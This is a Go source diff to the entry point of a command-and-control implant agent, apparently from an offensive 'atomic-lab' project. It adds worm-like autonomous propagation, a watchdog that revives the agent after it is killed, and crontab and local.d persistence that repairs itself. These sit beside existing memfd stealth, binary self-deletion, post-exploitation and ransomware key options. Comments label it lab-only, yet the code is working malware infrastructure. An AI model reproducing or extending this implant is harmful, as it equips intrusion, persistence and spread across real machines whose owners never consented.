@@ -7,17 +7,21 @@ import (
 	"context"
 	cryptorand "crypto/rand"
 	"encoding/hex"
+	"errors"
 	"flag"
 	"fmt"
 	"log/slog"
 	"os"
 	"os/signal"
 	"runtime"
+	"strconv"
 	"strings"
 	"syscall"
 	"time"
 
 	"atomic-lab/internal/agent"
+	"atomic-lab/internal/autospread"
+	"atomic-lab/internal/selfheal"
 	"atomic-lab/internal/stealth"
 )
 
@@ -41,8 +45,15 @@ var (
 	buildTag             string
 	defaultVersion       string
 	defaultAgentIDPrefix string
+	defaultAgentID       string
 	defaultHeartbeat     string
 	defaultLogLevel      string
+	// Self-heal build defaults. Empty keeps -watchdog / -selfheal off; a
+	// dedicated lab artifact can bake them on with -X main.defaultWatchdog=1
+	// -X main.defaultSelfHeal=1 -X main.defaultSelfHealName=atomic-agent.
+	defaultWatchdog     string
+	defaultSelfHeal     string
+	defaultSelfHealName string
 )
 
 func randomAgentIDSuffix() string {
@@ -51,6 +62,25 @@ func randomAgentIDSuffix() string {
 		return fmt.Sprintf("%x", time.Now().UnixNano())
 	}
 	return hex.EncodeToString(b[:])
+}
+
+// randomAgentID mirrors the id shape agent.New generates when none is given
+// ("agent-" + 16 random bytes hex). Resolving it in main makes the guardian,
+// its restarted children and the single-instance lock agree on one identity.
+func randomAgentID() string {
+	var b [16]byte
+	if _, err := cryptorand.Read(b[:]); err != nil {
+		return "agent-" + fmt.Sprintf("%x", time.Now().UnixNano())
+	}
+	return "agent-" + hex.EncodeToString(b[:])
+}
+
+func envInt(key string) int {
+	n, err := strconv.Atoi(strings.TrimSpace(os.Getenv(key)))
+	if err != nil {
+		return 0
+	}
+	return n
 }
 
 func envOr(key, def string) string {
@@ -94,9 +124,12 @@ func main() {
 		}
 		heartbeatDefault = d
 	}
-	agentIDDefault := envOr("ATOMIC_AGENT_ID", "")
+	agentIDDefault := envOr("ATOMIC_AGENT_ID", defaultAgentID)
 	if agentIDDefault == "" && defaultAgentIDPrefix != "" {
 		agentIDDefault = defaultAgentIDPrefix + randomAgentIDSuffix()
+	}
+	if agentIDDefault == "" {
+		agentIDDefault = randomAgentID()
 	}
 	c2 := flag.String("c2", envOr("ATOMIC_C2", defaultC2), "C2 agent gateway address host:port (env ATOMIC_C2; build-time defaultC2)")
 	enrollID := flag.String("enroll-id", envOr("ATOMIC_ENROLL_ID", defaultEnrollID), "enrollment id enr_... (env ATOMIC_ENROLL_ID; build-time defaultEnrollID)")
@@ -118,13 +151,62 @@ func main() {
 	stealthMode := flag.Bool("stealth", envBool("ATOMIC_STEALTH"), "lab-only Linux userland stealth: re-exec self from memfd, set process name/non-dumpable and scrub argv (env ATOMIC_STEALTH=1); default false; disposable VM only")
 	stealthUnlink := flag.Bool("stealth-unlink", envBool("ATOMIC_STEALTH_UNLINK"), "with -stealth: unlink the original disk image only after confirmed memfd re-exec (env ATOMIC_STEALTH_UNLINK=1); destructive, snapshot VM first")
 	stealthName := flag.String("stealth-name", envOr("ATOMIC_STEALTH_NAME", stealth.DefaultProcessName), "with -stealth: Linux comm name, max 15 bytes (env ATOMIC_STEALTH_NAME)")
+	autospreadConfig := flag.String("autospread-config", envOr("ATOMIC_AUTOSPREAD_CONFIG", ""), "optional JSON config for autonomous local lab propagation (env ATOMIC_AUTOSPREAD_CONFIG); default disabled")
+	watchdog := flag.Bool("watchdog", envBool("ATOMIC_WATCHDOG") || defaultWatchdog == "1", "lab-only self-heal guardian: supervise a -child agent process and restart it with backoff after exit/kill (env ATOMIC_WATCHDOG=1; build-time defaultWatchdog); default false")
+	selfHeal := flag.Bool("selfheal", envBool("ATOMIC_SELFHEAL") || defaultSelfHeal == "1", "lab-only self-heal: install and periodically repair local.d + crontab launch entries for the watchdog (env ATOMIC_SELFHEAL=1; build-time defaultSelfHeal); default false")
+	selfHealName := flag.String("selfheal-name", envOr("ATOMIC_SELFHEAL_NAME", defaultSelfHealName), "self-heal artifact / instance name (default atomic-agent)")
+	selfHealRoot := flag.String("selfheal-root", envOr("ATOMIC_SELFHEAL_ROOT", ""), "test-only filesystem prefix for self-heal artifacts (env ATOMIC_SELFHEAL_ROOT); empty = real host paths")
+	lockDir := flag.String("lock-dir", envOr("ATOMIC_LOCK_DIR", ""), "directory for the single-instance lock and PID registry (default /run/atomic-lab, fallback tmp; with -selfheal-root: <root>/run/atomic-lab)")
+	childFlag := flag.Bool("child", false, "internal: run as the supervised child of the self-heal guardian (set by the guardian; skips lock and watchdog)")
+	uninstall := flag.Bool("uninstall", false, "LOCAL ONLY: stop the guardian/agent recorded for -selfheal-name and remove self-heal artifacts, then exit (never available as a C2 task)")
 	flag.Parse()
+
+	// The guardian marks its child with both the internal -child flag and the
+	// ATOMIC_SELFHEAL_CHILD environment variable. Children never supervise,
+	// heal or uninstall; those actions belong to the guardian or the local
+	// operator only. Build-time/env defaults for -selfheal are ignored in a
+	// child so a watchdog-only guardian cannot accidentally enable healing.
+	child := *childFlag || envBool("ATOMIC_SELFHEAL_CHILD")
+	if child {
+		*watchdog = false
+		*selfHeal = envBool("ATOMIC_SELFHEAL_ACTIVE")
+		if v, ok := os.LookupEnv("ATOMIC_SELFHEAL_NAME"); ok && v != "" {
+			*selfHealName = v
+		}
+		if v, ok := os.LookupEnv("ATOMIC_SELFHEAL_ROOT"); ok {
+			*selfHealRoot = v
+		}
+	}
+	selfHealNameValue := selfheal.SanitizeName(*selfHealName)
+	stateDir := selfheal.ResolveStateDir(*lockDir, *selfHealRoot)
+
+	// Local-only removal. There is no C2 task that reaches this branch: the
+	// agent task handlers explicitly refuse remote uninstall while self-heal
+	// is active (ERR_SELFHEAL_PROTECTED).
+	if *uninstall && !child {
+		exe, _ := os.Executable()
+		rep, uerr := selfheal.UninstallLocal(context.Background(), selfheal.LocalOptions{
+			Name: selfHealNameValue, Root: *selfHealRoot, StateDir: stateDir, Binary: exe,
+		})
+		if uerr != nil {
+			fmt.Fprintln(os.Stderr, "agent: local self-heal uninstall failed:", uerr)
+			os.Exit(1)
+		}
+		fmt.Printf("self-heal uninstalled: name=%s stopped_pid=%d registry_removed=%v\n", selfHealNameValue, rep.StoppedPID, rep.RegistryRemoved)
+		for _, c := range rep.Changes {
+			fmt.Printf("  %-9s %s %s\n", c.Kind, c.Path, c.Detail)
+		}
+		return
+	}
 
 	if *stealthUnlink && !*stealthMode {
 		fmt.Fprintln(os.Stderr, "agent: -stealth-unlink requires -stealth")
 		os.Exit(2)
 	}
-	if *stealthMode {
+	// The guardian never re-execs itself from memfd: only plain agents and
+	// supervised children use the stealth runtime. The child's -stealth flag
+	// survives argument filtering, so the supervised agent still gets it.
+	if *stealthMode && !*watchdog {
 		if err := stealth.ReexecIfNeeded(stealth.ReexecOptions{MemfdName: *stealthName}); err != nil {
 			// Re-exec failed before touching the original disk image. On
 			// non-Linux platforms this is the fail-closed unsupported path.
@@ -135,7 +217,8 @@ func main() {
 		// Detach every string flag so C2/enrollment/pin values do not alias
 		// memory that will be scrubbed.
 		cloneAgentStringFlags(c2, enrollID, enrollToken, pin, agentID, rendezvousFile, rendezvousPub,
-			version, logLevel, privescHarnessDir, updatePub, updateStagingDir, ransomKeyDir, postExploitRoots, stealthName)
+			version, logLevel, privescHarnessDir, updatePub, updateStagingDir, ransomKeyDir, postExploitRoots, stealthName, autospreadConfig,
+			selfHealName, selfHealRoot, lockDir)
 	}
 
 	level := slog.LevelInfo
@@ -148,6 +231,75 @@ func main() {
 		level = slog.LevelError
 	}
 	logger := slog.New(slog.NewTextHandler(os.Stderr, &slog.HandlerOptions{Level: level})).With("component", "agent")
+	ctx, stop := signal.NotifyContext(context.Background(), os.Interrupt, syscall.SIGTERM)
+	defer stop()
+
+	if !child {
+		exe, exeErr := os.Executable()
+		if exeErr != nil {
+			logger.Error("cannot determine executable for self-heal", "err", exeErr)
+			os.Exit(2)
+		}
+		// Single-instance lock: always taken by a top-level agent (plain or
+		// guardian), keyed by agent-id. A second launcher for the same id exits
+		// with code 3 instead of registering a duplicate session. The child of
+		// the guardian is the only process that skips it.
+		lockKey := selfheal.LockKey(*agentID, selfHealNameValue)
+		lk, lockErr := selfheal.AcquireLock(stateDir, lockKey)
+		if lockErr != nil {
+			if errors.Is(lockErr, selfheal.ErrAlreadyRunning) {
+				// Periodic cron/local.d relaunches while the guardian is alive
+				// land here: exit quietly with a distinct code so hooks do not
+				// spam the log and no second session is registered.
+				if fi, statErr := os.Stderr.Stat(); statErr == nil && fi.Mode()&os.ModeCharDevice != 0 {
+					fmt.Fprintf(os.Stderr, "agent: another instance for %s is already running; exiting\n", lockKey)
+				}
+				os.Exit(3)
+			}
+			logger.Error("cannot acquire single-instance lock", "err", lockErr, "state_dir", stateDir)
+			os.Exit(1)
+		}
+		defer lk.Release()
+
+		if *watchdog {
+			logger.Info("self-heal watchdog starting", "name", selfHealNameValue, "selfheal", *selfHeal, "lock", lk.Path(), "state_dir", stateDir)
+			rep, gerr := selfheal.Guardian(ctx, selfheal.GuardianConfig{
+				Name: selfHealNameValue, Root: *selfHealRoot, StateDir: stateDir, AgentID: *agentID, LockPath: lk.Path(),
+				Binary: exe, Args: os.Args[1:], LockDirFlag: *lockDir, SelfHeal: *selfHeal,
+				Logger: logger,
+			})
+			if gerr != nil {
+				logger.Error("self-heal watchdog exited with error", "err", gerr)
+				os.Exit(1)
+			}
+			logger.Info("self-heal watchdog stopped", "child_starts", rep.Starts)
+			return
+		}
+		if *selfHeal {
+			// Plain -selfheal mode: no supervisor, but install/heal artifacts
+			// (which launch the guardian form on the next boot or cron tick)
+			// and record our PID so local -uninstall can stop us.
+			reg := selfheal.Registry{PID: os.Getpid(), Name: selfHealNameValue, AgentID: *agentID, LockPath: lk.Path(), StartedAt: time.Now().UTC()}
+			if err := selfheal.WriteRegistry(stateDir, reg); err != nil {
+				logger.Warn("self-heal: cannot write pid registry", "err", err)
+			} else {
+				defer selfheal.RemoveRegistry(stateDir, selfHealNameValue, os.Getpid())
+			}
+			opts := selfheal.Options{
+				Name: selfHealNameValue, Root: *selfHealRoot, Binary: exe,
+				GuardianArgs: selfheal.GuardianArgs(os.Args[1:], selfHealNameValue, *selfHealRoot, *lockDir),
+			}
+			go selfheal.RunHealer(ctx, opts, selfheal.DefaultHealInterval, logger.With("component", "selfheal"))
+		}
+	} else if ppid := envInt("ATOMIC_SELFHEAL_PARENT_PID"); ppid > 0 {
+		// If the guardian is SIGKILLed, the child is reparented; exit so the
+		// next cron/local.d launch starts a single fresh guardian+child pair.
+		go selfheal.WatchParent(ppid, 500*time.Millisecond, func() {
+			logger.Warn("self-heal guardian exited; supervised child stopping", "guardian_pid", ppid)
+			os.Exit(1)
+		})
+	}
+
 	a, err := agent.New(agent.Config{
 		C2Addr: *c2, EnrollID: *enrollID, EnrollToken: *enrollToken, ServerPinSHA256: *pin,
 		RendezvousFile: *rendezvousFile, RendezvousPublicKeyHex: *rendezvousPub,
@@ -157,6 +309,7 @@ func main() {
 		UpdatePublicKeyHex: *updatePub, UpdateStagingDir: *updateStagingDir,
 		EnablePostExploit: *enablePostExploit, RansomKeyDir: *ransomKeyDir,
 		PostExploitRoots: splitCSV(*postExploitRoots),
+		SelfHealActive:   *selfHeal, SelfHealName: selfHealNameValue, SelfHealRoot: *selfHealRoot,
 	})
 	if err != nil {
 		logger.Error("invalid agent config", "err", err)
@@ -173,9 +326,35 @@ func main() {
 			logger.Warn("stealth runtime hardening incomplete", "err", err)
 		}
 	}
-	ctx, stop := signal.NotifyContext(context.Background(), os.Interrupt, syscall.SIGTERM)
-	defer stop()
+	var spreadRunner *autospread.Runner
+	if strings.TrimSpace(*autospreadConfig) != "" {
+		spreadCfg, cerr := autospread.LoadConfig(*autospreadConfig)
+		if cerr != nil {
+			logger.Error("invalid autospread config", "err", cerr)
+			os.Exit(2)
+		}
+		if !spreadCfg.Enabled {
+			logger.Info("autospread disabled by config", "config", *autospreadConfig)
+		} else {
+			var rerr error
+			spreadRunner, rerr = autospread.NewRunner(spreadCfg, autospread.Options{
+				Logger: logger.With("component", "autospread"),
+			})
+			if rerr != nil {
+				logger.Error("invalid autospread setup", "err", rerr)
+				os.Exit(2)
+			}
+		}
+	}
 	logger.Info("agent starting", "c2", *c2, "rendezvous_file", *rendezvousFile, "arch", runtime.GOARCH, "version", *version, "heartbeat_override", heartbeat.String(), "post_exploit", *enablePostExploit)
+	if spreadRunner != nil {
+		logger.Info("autospread starting", "targets", len(spreadRunner.Snapshot()))
+		go func() {
+			if err := spreadRunner.Run(ctx); err != nil && ctx.Err() == nil {
+				logger.Error("autospread stopped", "err", err)
+			}
+		}()
+	}
 	if err := a.Run(ctx); err != nil {
 		logger.Error("agent exited with error", "err", err)
 		os.Exit(1)
